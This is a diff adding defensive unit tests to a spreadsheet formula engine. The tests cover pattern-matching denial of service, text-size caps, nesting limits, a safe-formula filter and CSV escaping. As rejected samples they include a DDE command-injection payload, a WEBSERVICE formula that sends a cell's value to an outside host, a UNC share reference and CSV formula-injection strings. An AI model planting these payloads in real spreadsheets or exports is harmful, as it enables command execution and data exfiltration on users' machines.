@@ -1,7 +1,7 @@
 import { describe, expect, it } from "vitest";
 
-import { createEvaluator, dropSheetIn, FormulaError, literalValue, renameSheetIn, shiftIn, valueText } from "./sheet-formula.ts";
-import type { SheetTab } from "./sheet.ts";
+import { createEvaluator, dropSheetIn, FormulaError, literalValue, MAX_TEXT, plainFormula, renameSheetIn, shiftIn, valueText } from "./sheet-formula.ts";
+import { csvField, type SheetTab } from "./sheet.ts";
 
 const by = { kind: "person", id: "p" } as const;
 function tab(id: string, name: string, cells: Record<string, string>, rows = 100, columns = 26): SheetTab {
@@ -85,5 +85,56 @@ describe("sheet formulas", () => {
   it("follows a renamed tab and breaks references to a deleted one", () => {
     expect(renameSheetIn("=Data!A1+'data'!B2+A1", "Data", "My data")).toBe("='My data'!A1+'My data'!B2+A1");
     expect(dropSheetIn("=Data!A1+1", "data")).toBe("=#REF!+1");
+  });
+
+  it("matches * and ? in criteria without a regular expression, so a long pattern can't hold the server", () => {
+    const long = "a".repeat(120);
+    const started = Date.now();
+    const v = values([tab("t1", "Sheet1", { A1: long, A2: "apple", A3: "apricot", A4: "Banana", B1: `=COUNTIF(A1:A4,"*a*a*a*a*a*a*b")`, B2: '=COUNTIF(A1:A4,"ap*")', B3: '=COUNTIF(A1:A4,"?anana")', B4: '=COUNTIF(A1:A4,"<>*a*")' })]);
+    expect([v("B1"), v("B2"), v("B3"), v("B4")]).toEqual(["0", "2", "1", "0"]);
+    expect(Date.now() - started).toBeLessThan(1_000);
+  });
+
+  it("caps text a formula makes, so doubling text can't fill the memory", () => {
+    const cells: Record<string, string> = { A1: "x".repeat(1_000) };
+    for (let row = 2; row <= 40; row++) cells[`A${row}`] = `=A${row - 1}&A${row - 1}`;
+    const v = values([tab("t1", "Sheet1", { ...cells, B1: "=CONCAT(A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5)", B2: '=TEXTJOIN(",",TRUE,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5,A5)', B3: '=SUBSTITUTE(A5,"x","xxxxxxxxxx")', B4: '=SUBSTITUTE(A1,"x","yy")' }, 100)]);
+    expect(v("A5")).toHaveLength(16_000);
+    expect(v("A6")).toHaveLength(32_000);
+    expect(v("A7")).toBe("#VALUE!");
+    expect(v("A40")).toBe("#VALUE!");
+    expect([v("B1"), v("B2"), v("B3")]).toEqual(["#VALUE!", "#VALUE!", "#VALUE!"]);
+    expect(v("B4")).toHaveLength(2_000);
+    expect(MAX_TEXT).toBe(32_767);
+  });
+
+  it("answers MIN and MAX over a big range, and refuses a formula nested too deep, without throwing", () => {
+    const cells: Record<string, string> = {};
+    for (let row = 1; row <= 5_000; row++) for (const col of ["A", "B", "C", "D", "E", "F", "G", "H", "I", "J", "K", "L", "M", "N", "O", "P", "Q", "R", "S", "T"]) cells[`${col}${row}`] = String(row);
+    const v = values([tab("t1", "Sheet1", { ...cells, U1: "=MIN(A:T,A:T)", U2: "=MAX(A:T)", U3: `=${"-".repeat(300)}1`, U4: `=${"(".repeat(100)}1${")".repeat(100)}`, U5: "=-(-(1))" }, 5_000, 30)]);
+    expect([v("U1"), v("U2"), v("U3"), v("U4"), v("U5")]).toEqual(["1", "5000", "#ERROR!", "#ERROR!", "1"]);
+  });
+
+  it("calls a formula plain only when Sheets computes it and it names only its own tabs", () => {
+    const tabs = ["Sheet1", "Q1 plan"];
+    expect(plainFormula("=SUM(A1:A3)+'Q1 plan'!B2", tabs)).toBe(true);
+    expect(plainFormula("=sum(a1)", tabs)).toBe(true);
+    expect(plainFormula('=WEBSERVICE("http://example.com/?"&B1)', tabs)).toBe(false);
+    expect(plainFormula("=cmd|'/C calc'!A0", tabs)).toBe(false);
+    expect(plainFormula("='\\\\host\\share\\[x.xlsx]S'!A1", tabs)).toBe(false);
+    expect(plainFormula("=Other!A1", tabs)).toBe(false);
+    expect(plainFormula("=HYPERLINK(\"http://x\")", tabs)).toBe(false);
+    expect(plainFormula("=1+", tabs)).toBe(false);
+    expect(plainFormula("=foo", tabs)).toBe(false);
+  });
+
+  it("keeps CSV fields that a spreadsheet would run as a formula as text, and plain numbers as numbers", () => {
+    expect(csvField("=1+1")).toBe("'=1+1");
+    expect(csvField("-1+cmd|'/C calc'!A0")).toBe("'-1+cmd|'/C calc'!A0");
+    expect(csvField("+1 555 0100")).toBe("'+1 555 0100");
+    expect(csvField("@SUM(A1)")).toBe("'@SUM(A1)");
+    expect(csvField("-12.5")).toBe("-12.5");
+    expect(csvField("+3e5")).toBe("+3e5");
+    expect(csvField("a,b")).toBe('"a,b"');
   });
 });
